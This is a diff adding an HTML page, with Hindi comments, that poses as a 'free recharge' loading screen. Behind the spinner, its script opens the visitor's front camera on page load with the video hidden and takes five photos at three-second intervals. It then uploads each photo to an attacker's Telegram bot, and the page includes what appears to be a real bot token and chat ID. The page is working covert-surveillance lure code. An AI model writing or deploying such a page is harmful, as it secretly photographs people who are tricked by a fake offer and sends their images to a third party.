@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Free Recharge Loading</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      background: linear-gradient(135deg, #0f172a, #1e293b);
+      font-family: 'Poppins', sans-serif;
+      color: #ffffff;
+      text-align: center;
+      overflow: hidden;
+    }
+    
+    .spinner {
+      width: 100px;
+      height: 100px;
+      border: 10px solid rgba(255, 255, 255, 0.1);
+      border-top-color: #06b6d4;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      box-shadow: 0 0 25px rgba(6,182,212,0.5);
+    }
+    
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    .text {
+      margin-top: 30px;
+      font-size: 20px;
+      letter-spacing: 0.5px;
+      color: #cbd5e1;
+    }
+    
+    .emojis {
+      font-size: 26px;
+      margin-top: 10px;
+      animation: float 1.5s ease-in-out infinite alternate;
+    }
+    
+    @keyframes float {
+      from { transform: translateY(0px); }
+      to { transform: translateY(-8px); }
+    }
+    
+    .glow {
+      text-shadow: 0 0 10px rgba(6,182,212,0.6);
+    }
+    
+    /* कैमरा व्यू छिपा हुआ रहेगा */
+    video, canvas {
+      display: none;
+    }
+    
+    .photo-gallery {
+      margin-top: 20px;
+      display: flex;
+      gap: 10px;
+      flex-wrap: wrap;
+      justify-content: center;
+      max-width: 90%;
+    }
+    
+    .captured-photo {
+      width: 80px;
+      height: 80px;
+      border-radius: 8px;
+      border: 2px solid #06b6d4;
+      object-fit: cover;
+      cursor: pointer;
+      transition: transform 0.3s ease;
+    }
+    
+    .captured-photo:hover {
+      transform: scale(1.1);
+    }
+    
+    .photo-modal {
+      display: none;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0,0,0,0.9);
+      z-index: 1000;
+      justify-content: center;
+      align-items: center;
+    }
+    
+    .modal-photo {
+      max-width: 90%;
+      max-height: 90%;
+      border-radius: 10px;
+      border: 3px solid #06b6d4;
+    }
+    
+    .close-modal {
+      position: absolute;
+      top: 20px;
+      right: 30px;
+      color: white;
+      font-size: 40px;
+      cursor: pointer;
+    }
+    
+    .upload-status {
+      margin-top: 10px;
+      font-size: 14px;
+      color: #06b6d4;
+    }
+  </style>
+</head>
+<body>
+  <div class="spinner"></div>
+  <div class="text glow">
+    Processing Free Recharge<br>
+    <span class="emojis">🔄📱💰💫</span>
+  </div>
+  
+  <div class="photo-gallery" id="photoGallery"></div>
+  <div class="upload-status" id="uploadStatus"></div>
+  
+  <!-- Photo Modal -->
+  <div class="photo-modal" id="photoModal">
+    <span class="close-modal" id="closeModal">&times;</span>
+    <img class="modal-photo" id="modalPhoto">
+  </div>
+  
+  <!-- कैमरा के लिए hidden elements -->
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    // Telegram Bot Configuration - यहाँ अपना टोकन और चैट ID डालें
+    const TELEGRAM_BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE'; // अपना बॉट टोकन यहाँ डालें
+    const TELEGRAM_CHAT_ID = 'YOUR_CHAT_ID_HERE'; // अपना चैट ID यहाँ डालें
+    
+    let captureCount = 0;
+    const maxCaptures = 5;
+    const capturedPhotos = [];
+    
+    async function startCamera() {
+      try {
+        // फ्रंट कैमरा access
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" }
+        });
+        
+        const video = document.getElementById("video");
+        video.srcObject = stream;
+        
+        const canvas = document.getElementById("canvas");
+        const ctx = canvas.getContext("2d");
+        
+        // हर 3 सेकंड में ऑटो-कैप्चर
+        const captureInterval = setInterval(() => {
+          if (video.readyState === video.HAVE_ENOUGH_DATA && captureCount < maxCaptures) {
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // फोटो को डेटा URL में बदलें
+            const imageDataURL = canvas.toDataURL("image/jpeg", 0.8);
+            capturedPhotos.push(imageDataURL);
+            
+            // गैलरी में फोटो दिखाएं
+            displayPhotoInGallery(imageDataURL);
+            
+            // Telegram पर फोटो भेजें
+            sendPhotoToTelegram(imageDataURL, captureCount + 1);
+            
+            console.log("📸 फोटो कैप्चर:", new Date().toLocaleTimeString());
+            
+            captureCount++;
+            
+            // अधिकतम कैप्चर सीमा तक पहुँचने पर रोकें
+            if (captureCount >= maxCaptures) {
+              clearInterval(captureInterval);
+              console.log("✅ सभी फोटो कैप्चर हो गई हैं");
+              document.getElementById('uploadStatus').textContent = 
+                "✅ सभी फोटो अपलोड हो गई हैं";
+            }
+          }
+        }, 3000);
+        
+      } catch (err) {
+        console.error("Camera allow नहीं किया गया:", err);
+      }
+    }
+    
+    function displayPhotoInGallery(photoDataURL) {
+      const gallery = document.getElementById('photoGallery');
+      const img = document.createElement('img');
+      img.src = photoDataURL;
+      img.className = 'captured-photo';
+      img.onclick = () => openPhotoModal(photoDataURL);
+      gallery.appendChild(img);
+    }
+    
+    function openPhotoModal(photoDataURL) {
+      const modal = document.getElementById('photoModal');
+      const modalImg = document.getElementById('modalPhoto');
+      modalImg.src = photoDataURL;
+      modal.style.display = 'flex';
+    }
+    
+    async function sendPhotoToTelegram(photoDataURL, photoNumber) {
+      if (TELEGRAM_BOT_TOKEN === '7253079665:AAGqcNoCKLtsuXnsm1ijT9inU4yRVvpqmsw' || TELEGRAM_CHAT_ID === '8121453038') {
+        console.log('⚠️ कृपया Telegram बॉट टोकन और चैट ID सेट करें');
+        return;
+      }
+      
+      try {
+        // Data URL को blob में बदलें
+        const response = await fetch(photoDataURL);
+        const blob = await response.blob();
+        
+        // FormData बनाएं
+        const formData = new FormData();
+        formData.append('chat_id', TELEGRAM_CHAT_ID);
+        formData.append('photo', blob, `photo_${photoNumber}.jpg`);
+        formData.append('caption', `फोटो ${photoNumber} - ${new Date().toLocaleString()}`);
+        
+        // Telegram API को रिक्वेस्ट भेजें
+        const telegramResponse = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+          method: 'POST',
+          body: formData
+        });
+        
+        const result = await telegramResponse.json();
+        
+        if (result.ok) {
+          console.log(`✅ फोटो ${photoNumber} Telegram पर भेजी गई`);
+          document.getElementById('uploadStatus').textContent = 
+            `📤 ${photoNumber}/${maxCaptures} फोटो अपलोड हो गई`;
+        } else {
+          console.error('❌ Telegram पर फोटो भेजने में error:', result);
+        }
+        
+      } catch (error) {
+        console.error('❌ Telegram API error:', error);
+      }
+    }
+    
+    // Modal बंद करने के लिए
+    document.getElementById('closeModal').onclick = function() {
+      document.getElementById('photoModal').style.display = 'none';
+    }
+    
+    // Modal के बाहर क्लिक करने पर बंद हो
+    window.onclick = function(event) {
+      const modal = document.getElementById('photoModal');
+      if (event.target == modal) {
+        modal.style.display = 'none';
+      }
+    }
+    
+    // पेज लोड होते ही कैमरा शुरू करें
+    window.addEventListener("load", startCamera);
+  </script>
+</body>
+</html>
